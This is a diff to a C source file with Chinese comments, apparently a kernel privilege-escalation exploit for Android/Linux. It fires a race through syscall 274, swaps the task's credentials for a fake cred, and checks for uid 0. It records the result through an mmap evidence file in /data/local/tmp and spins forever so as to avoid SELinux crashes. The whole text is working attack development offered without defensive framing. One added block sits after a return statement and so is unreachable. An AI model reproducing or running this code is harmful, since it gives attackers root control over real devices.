@@ -2984,6 +2984,7 @@ static volatile int g_w_spin_go, g_w_spin_done;
 static volatile int g_trig_go;
 static volatile int g_verify_go;   /* ★A586: main 触发完成后通知 W 自己取证 */
 static volatile int g_trig_ret = -777, g_trig_errno, g_trig_done;
+static volatile unsigned *g_ev;   /* ★A594: mmap 证据通道（无 syscall 存 getuid 结果） */
 /* ★A583: 官方缓解 —— 盖章线程与触发线程绑到不同 CPU，且盖章后只做用户态自旋 */
 
 static void *trig_thread_fn(void *arg)
@@ -3000,9 +3001,10 @@ static void *trig_thread_fn(void *arg)
     /* ★A580b: 只触发一次 —— 第一次 erase 已改写树，重复触发会读到被改过的树（KP1977 fault 在 +0x20） */
     g_trig_ret = (int)syscall(274, (int)g_tid_w, &sa, 0);
     g_trig_errno = errno;
-    /* ★A587: sched_setattr 一返回就立刻自证 uid —— 即使随后整机崩，证据已落盘 */
+    /* ★A594: sched_setattr 一返回就自证 uid —— 先存 mmap（无 syscall），再视情况落盘 */
     { int _uv = (int)syscall(SYS_getuid);
-      char _bv[96]; snprintf(_bv, sizeof _bv, "trig-verify uid=%d (0=SUCCESS)", _uv); mark(_bv); }
+      if (g_ev) { g_ev[0] = 0x47530000u | ((unsigned)_uv & 0xffffu); g_ev[1] = 0x4f4b4f4bu; __sync_synchronize(); }
+      if (_uv != 0) { char _bv[96]; snprintf(_bv, sizeof _bv, "trig-verify uid=%d (0=SUCCESS)", _uv); mark(_bv); } }
     g_trig_done = 1; __sync_synchronize();
     for (;;) __asm__ __volatile__("yield" ::: "memory");
     return 0;
@@ -3356,14 +3358,17 @@ static void *w_thr(void *a)
         if (getenv("G12_W_VERIFY")) {   /* ★A586: 等 main 触发完成后，由 W 自己读 uid（链围绕 W 的 task） */
             while (!g_verify_go) __asm__ __volatile__("yield" ::: "memory");
             { int _uf = (int)syscall(SYS_getuid);
-              char _bf[96]; snprintf(_bf, sizeof _bf, "w-verify getuid=%d (0=SUCCESS)", _uf); mark(_bf); }
-            { char _pf[64], _bb[256]; int _fd, _n2;
+              if (g_ev) { g_ev[4] = 0x47530000u | ((unsigned)_uf & 0xffffu); g_ev[5] = 0x57565756u; __sync_synchronize(); }
+              if (_uf != 0) { char _bf[96]; snprintf(_bf, sizeof _bf, "w-verify getuid=%d (0=SUCCESS)", _uf); mark(_bf); }
+              if (_uf == 2000) {   /* ★A595: 只有 uid 未变时才允许 open/read（假 cred 下会崩在 SELinux） */
+            char _pf[64], _bb[256]; int _fd, _n2;
               snprintf(_pf, sizeof _pf, "/proc/%d/status", (int)getpid());
               _fd = open(_pf, O_RDONLY); _n2 = 0;
               if (_fd >= 0) { _n2 = (int)read(_fd, _bb, sizeof _bb - 1); close(_fd); }
               if (_n2 > 0) { char *_u; _bb[_n2] = 0;
                   _u = strstr(_bb, "Uid:");
                   if (_u) { char *_nl = strchr(_u, '\n'); if (_nl) *_nl = 0; mark(_u); } } }
+              }
         }
         for (;;) __asm__ __volatile__("yield" ::: "memory"); }
     /* A259: **stamp 之后绝不能有任何 syscall**（mark=open/write/fsync 会覆盖刚涂的栈区）
@@ -3874,12 +3879,26 @@ static int run_stage(uint64_t pc, uint64_t right)
             mark("trig-thread-start");
             __sync_synchronize(); g_trig_go = 1;
             { int _w9; for (_w9 = 0; _w9 < 200000 && !g_trig_done; _w9++) __asm__ __volatile__("yield" ::: "memory"); }
-            __sync_synchronize(); g_verify_go = 1;   /* ★A586: 放行 W 自己取证 */
+            /* ★A595: **先**读 uid（纯 syscall，不走 LSM），命中 0 就立刻冻结 ——
+             * 因为此时 cred->security=NULL，任何 open/write 都会让内核在 SELinux 里崩掉。 */
+            { int _u1 = (int)syscall(SYS_getuid);
+              if (g_ev) { g_ev[6] = 0x47530000u | ((unsigned)_u1 & 0xffffu); g_ev[7] = 0x52454143u; __sync_synchronize(); }
+              if (_u1 == 0) {
+                  if (g_ev) g_ev[2] = 0x47530000u;   /* uid=0 已证实 */
+                  for (;;) { long _k3; for (_k3 = 0; _k3 < 2000000; _k3++) __asm__ __volatile__("yield" ::: "memory"); }
+              } }
+            __sync_synchronize(); g_verify_go = 1;   /* ★A586: 放行 W 自己取证（仅在 uid 未变时） */
             { char _bt[96]; snprintf(_bt, sizeof _bt, "trig-ret=%d errno=%d done=%d",
                 g_trig_ret, g_trig_errno, g_trig_done); mark(_bt); }
-            /* ★A585: 毫秒级连续取证 —— 第一次 getuid 立刻落盘，命中 0 立刻落盘 */
+            /* ★A594: 先存 mmap；若 uid 已是 0，则**停止一切系统调用**，改纯自旋（交给外部读文件/读 /proc） */
             { int _u0 = (int)syscall(SYS_getuid);
-              char _b0[96]; snprintf(_b0, sizeof _b0, "fv-first=%d (0=SUCCESS)", _u0); mark(_b0); }
+              if (g_ev) { g_ev[2] = 0x47530000u | ((unsigned)_u0 & 0xffffu); g_ev[3] = 0x4d41494eu; __sync_synchronize(); }
+              if (_u0 == 0) {
+                  if (getenv("G12_MMAP_EV")) {
+                      for (;;) { long _k2; for (_k2 = 0; _k2 < 2000000; _k2++) __asm__ __volatile__("yield" ::: "memory"); }
+                  }
+              }
+              { char _b0[96]; snprintf(_b0, sizeof _b0, "fv-first=%d (0=SUCCESS)", _u0); mark(_b0); } }
             { int _n5, _hit = -1, _first = -1;
               for (_n5 = 0; _n5 < 4000; _n5++) {
                   int _u = (int)syscall(SYS_getuid);
@@ -4056,6 +4075,21 @@ static void *fake_watch(void *a){
 }
 int main(int argc, char **argv)
 {
+    /* ★A594: mmap 证据通道 —— 一旦 task->cred 被换成假 cred，mark() 的 open/write 会被 SELinux(NULL security)打死；
+     * 这里在触发前把文件映射好，之后仅用一次内存 store 记录 getuid 结果，不需要任何系统调用。 */
+    if (getenv("G12_MMAP_EV")) {
+        int _ef = open("/data/local/tmp/gl_ev.bin", O_RDWR | O_CREAT | O_TRUNC, 0666);
+        if (_ef >= 0 && ftruncate(_ef, 4096) == 0) {
+            void *_ep = mmap(NULL, 4096, PROT_READ | PROT_WRITE, MAP_SHARED, _ef, 0);
+            if (_ep != MAP_FAILED) {
+                unsigned *_pp = (unsigned *)_ep;
+                _pp[0] = 0xe0e0e0e0u; _pp[1] = 0; _pp[2] = 0; _pp[3] = 0;
+                __sync_synchronize();
+                g_ev = _pp;
+            }
+        }
+    }
+
     if (getenv("G12_FAKE_PAGE")) {
         g_fake = mmap((void*)GL_FAKE_ADDR, 4096, PROT_READ|PROT_WRITE,
                       MAP_PRIVATE|MAP_ANONYMOUS|MAP_FIXED, -1, 0);
@@ -4918,4 +4952,9 @@ skip_r1:
     printf("[-] no root, cred was not replaced\n");
     ms(200);
     return 3;
+
+    if (getenv("G12_HOLD")) {   /* ★A593: cred 被换成假 cred 后任何 exit 都会 exit_creds → put_cred(假) 崩；
+                                 * 必须永不退出，给外部 /proc 观察留窗口 */
+        for (;;) { long _k; for (_k = 0; _k < 2000000; _k++) __asm__ __volatile__("yield" ::: "memory"); }
+    }
 }
